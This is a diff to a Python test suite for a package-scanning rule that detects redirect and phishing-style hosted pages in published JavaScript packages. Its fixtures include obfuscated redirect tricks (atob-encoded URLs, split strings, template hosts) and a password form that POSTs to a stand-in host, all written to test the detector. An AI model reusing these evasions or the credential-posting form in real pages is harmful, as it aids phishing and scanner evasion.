@@ -12,6 +12,7 @@ by a script; built from the brief's description of it, not read). Every host is 
 """
 
 import json
+import time
 
 from hypothesis import given
 from hypothesis import strategies as st
@@ -119,9 +120,9 @@ def test_html_entries() -> None:
 
 
 def test_version_2() -> None:
-    assert HtmlRedirector.version == 2
+    assert HtmlRedirector.version == 7
     (finding,) = HtmlRedirector().evaluate_artifact(SNAP, FILES)
-    assert finding.rule_version == 2
+    assert finding.rule_version == 7
     assert "unwanted" not in finding.explanation.lower()
 
 
@@ -317,6 +318,10 @@ def test_external_host() -> None:
     assert external_host("https://Go.Example.Invalid./p") == "go.example.invalid"
     assert external_host("//cdn.example.invalid") == "cdn.example.invalid"
     assert external_host("http://8.8.8.8:80/") == "8.8.8.8"
+    # v4 (fix loop F5, R8-23): a substitution in front of a fixed domain is that domain, and
+    # literals joined with `+` are read as one
+    assert external_host("https://${h}.example.invalid") == "example.invalid"
+    assert external_host("ht' + 'tps://x.example.invalid/p'") == "x.example.invalid"
     for head in (
         "https://localhost/",
         "http://app.localhost",
@@ -324,7 +329,8 @@ def test_external_host() -> None:
         "http://192.168.1.1",
         "http://203.0.113.5",  # TEST-NET-3: reserved, not global
         "http://intranet/",
-        "https://${h}.example.invalid",
+        "https://${h}/x",  # built whole
+        "https://x.${tld}/",
         "/relative",
         "mailto:x@example.invalid",
     ):
@@ -372,3 +378,190 @@ def test_credential_sends_that_count() -> None:
         assert f"sends what is typed to `{to}" in explanation, send
     # The send must be in the same file as the field.
     assert _fire({"a.html": field.encode(), "b.js": b"fetch('https://x.example.invalid');"}) == []
+
+
+OAUTH_HELPER = b"""export function login(clientId, state) {
+  window.location.href = `https://github.com/login/oauth/authorize?client_id=${clientId}&state=${state}`;
+}
+"""
+
+
+def test_a_library_s_navigation_is_no_hosted_page() -> None:
+    # Review fix (v3): a 3-file OAuth helper (`dist/index.js`, `dist/index.mjs`) that sends
+    # the visitor to GitHub's authorize URL when the application calls `login` was MEDIUM on
+    # every release.
+    cjs = OAUTH_HELPER.replace(b"export function login", b"function login") + (
+        b"module.exports = { login };\n"
+    )
+    files = {
+        "package.json": _manifest(main="dist/index.js"),
+        "dist/index.js": cjs,
+        "dist/index.mjs": OAUTH_HELPER,
+        "dist/index.d.ts": b"export declare function login(c: string, s: string): void;",
+        "README.md": b"# oauth helper",
+    }
+    assert HtmlRedirector().evaluate_artifact(SNAP, files) == ()
+    # The same script with no exports, as a page's script, is still the shape.
+    page = {"package.json": _manifest(), "go.js": b"login('x', 'y');\n" + cjs.split(b"module")[0]}
+    assert "sends the visitor to `github.com`" in _finding(page)
+
+
+# --- Version 4 (fix loop F5, 2026-12-24) -------------------------------------------------------
+
+PRINT_HELPER = (
+    b'function printElement(el, title) { const win = window.open("", "_blank");'
+    b' win.document.write("<html><head><title>" + title + "</title></head><body>"'
+    b' + el.innerHTML + "</body></html>"); win.print(); }\nmodule.exports = printElement;\n'
+)
+
+
+def test_a_library_s_page_write_and_credential_send_count_only_at_load() -> None:
+    # R8-18: a "print an element" helper an application calls was MEDIUM as a hosted page
+    files = {
+        "package.json": _manifest(main="index.js"),
+        "index.js": PRINT_HELPER,
+        "index.d.ts": b"export declare function printElement(el: Element): void;",
+        "README.md": b"# print-elem",
+    }
+    assert _fire(files) == []
+    # the same write at the top level of the exporting file runs when a page loads it
+    top = PRINT_HELPER + b'document.write("<html><body>hi</body></html>");\n'
+    assert "writes a whole HTML page" in _finding({**files, "index.js": top})
+    # without exports, as a page's script: still the shape (as v2, v3)
+    page = PRINT_HELPER.replace(b"module.exports = printElement;", b"")
+    assert "writes a whole HTML page" in _finding({**files, "index.js": page})
+    # a credential form in a library sends when its caller asks; at load it is the shape
+    form = (
+        b'export function mount(el) { el.innerHTML = \'<input type="password" id="p">\';'
+        b" el.onsubmit = () => fetch('https://x.example.invalid/l', {method: 'POST'}); }\n"
+    )
+    assert hosted_page("index.js", form.decode()) == ()
+    loaded = form + b"mount(document.body);\n"
+    (shape,) = hosted_page("index.js", loaded.decode())
+    assert "password field" in shape.says
+
+
+IIFE_BUILD = b""""use strict";
+var GhOauth = (() => {
+  var __defProp = Object.defineProperty;
+  var __export = (target, all) => {
+    for (var name in all) __defProp(target, name, { get: all[name], enumerable: true });
+  };
+  var __toCommonJS = (mod) => mod;
+  var src_exports = {};
+  __export(src_exports, { authorize: () => authorize });
+  function authorize(id) {
+    window.location.href = `https://github.com/login/oauth/authorize?client_id=${id}`;
+  }
+  return __toCommonJS(src_exports);
+})();
+"""
+
+
+def test_an_esbuild_iife_build_is_a_library() -> None:
+    # R8-19: tsup's `dist/index.global.js` beside the cjs and esm builds was MEDIUM
+    cjs = OAUTH_HELPER.replace(b"export function login", b"function login") + (
+        b"module.exports = { login };\n"
+    )
+    files = {
+        "package.json": _manifest(main="dist/index.cjs", unpkg="dist/index.global.js"),
+        "dist/index.cjs": cjs,
+        "dist/index.js": OAUTH_HELPER,
+        "dist/index.global.js": IIFE_BUILD,
+        "index.d.ts": b"export {};",
+        "README.md": b"",
+        "LICENSE": b"",
+    }
+    assert _fire(files) == []
+    # the IIFE that sends the visitor away as it runs is a hosted page
+    running = IIFE_BUILD.replace(
+        b"  return __toCommonJS", b"  authorize('x');\n  return __toCommonJS"
+    )
+    assert "sends the visitor to `github.com`" in _finding(
+        {**files, "dist/index.global.js": running}
+    )
+
+
+def test_one_export_line_no_longer_hides_a_redirect() -> None:
+    # U9-3: v3 skipped any script with an export, so a UMD prologue hid a top-level redirect
+    umd = (
+        b"(function (root, factory) { if (typeof module === 'object' && module.exports) {"
+        b" module.exports = factory(); } else { root.X = factory(); } })(this, function () {"
+        b" return {}; });\n"
+    )
+    for navigation in (
+        b"window.location.href = 'https://x.example.invalid/p';",
+        b"setTimeout(function () { location.replace('https://x.example.invalid/p'); }, 50);",
+        b"window.onload = function () { location.href = 'https://x.example.invalid/p'; };",
+        b"document.addEventListener('DOMContentLoaded', () => {"
+        b" top.location = '//x.example.invalid'; });",
+    ):
+        assert "sends the visitor to `x.example.invalid`" in _finding(
+            {"index.js": umd + navigation}
+        )
+    assert (
+        _fire({"index.js": umd + b"function go() { location.href = 'https://x.example.invalid'; }"})
+        == []
+    )
+
+
+def test_more_navigation_forms_and_built_urls() -> None:
+    # R8-23: v2's cheap evasions
+    for script in (
+        b"location = 'https://x.example.invalid/p';",
+        b"location['href'] = 'https://x.example.invalid/p';",
+        b'window["location"] = "https://x.example.invalid/p";',
+        b"window.open('https://x.example.invalid/p', '_self');",
+        b"window.open(target, '_top'); var target = 'https://x.example.invalid/p';",
+        b"location.href = atob('aHR0cHM6Ly94LmV4YW1wbGUuaW52YWxpZC9w');",
+        b"location.href = 'ht' + 'tps://x.example.invalid/p';",
+        b"location.href = `https://${campaign}.x.example.invalid/p`;",
+    ):
+        assert "x.example.invalid" in _finding({"a.html": b"<script>" + script + b"</script>"}), (
+            script
+        )
+    for script in (
+        b"window.open('https://x.example.invalid/p', '_blank');",  # a new window
+        b"var location = 'https://x.example.invalid/p';",  # a variable of that name
+        b"location == 'https://x.example.invalid/p';",
+        b"location.href = atob(token);",
+        b"location.href = `https://${host}/p`;",
+    ):
+        assert _fire({"a.html": b"<script>" + script + b"</script>"}) == [], script
+
+
+def test_an_svg_page_and_inline_images() -> None:
+    # R8-23: an SVG runs its script when a browser opens it
+    svg = (
+        b"<svg xmlns='http://www.w3.org/2000/svg'><script>"
+        b"location.href = 'https://x.example.invalid/'</script></svg>"
+    )
+    assert "x.example.invalid" in _finding({"badge.svg": svg})
+    assert (
+        _fire({"badge.svg": b"<svg xmlns='http://www.w3.org/2000/svg'><path d='M0'/></svg>"}) == []
+    )
+    # inline `data:` images don't count towards the 64 KiB cap
+    image = b'<img src="data:image/png;base64,' + b"A" * 70_000 + b'">'
+    page = b"<html>" + image + META[META.index(b"<meta") :]
+    assert len(page) > MAX_SHAPE_BYTES and "a meta refresh" in _finding({"index.html": page})
+    # code past the cap is still a bundle
+    assert _fire({"index.html": b"<html>" + b"x" * MAX_SHAPE_BYTES + META}) == []
+
+
+def test_at_load_is_bounded() -> None:
+    # a library's at-load test parses the file once; a crafted one stays quick
+    nested = (
+        b"module.exports = 1;\n"
+        + b"(function(){" * 3000
+        + (b"location.href = 'https://x.example.invalid';" + b"})()" * 3000)
+    )
+    start = time.perf_counter()
+    assert len(nested) < MAX_SHAPE_BYTES
+    # past `MAX_DEPTH` functions: counts as running
+    assert _fire({"index.js": nested}) == ["static.html-redirector"]
+    many = (
+        b"module.exports = 1;\n"
+        + b"function f(){location.href='https://x.example.invalid'}\n" * 1000
+    )
+    assert _fire({"index.js": many}) == []
+    assert time.perf_counter() - start < 5.0
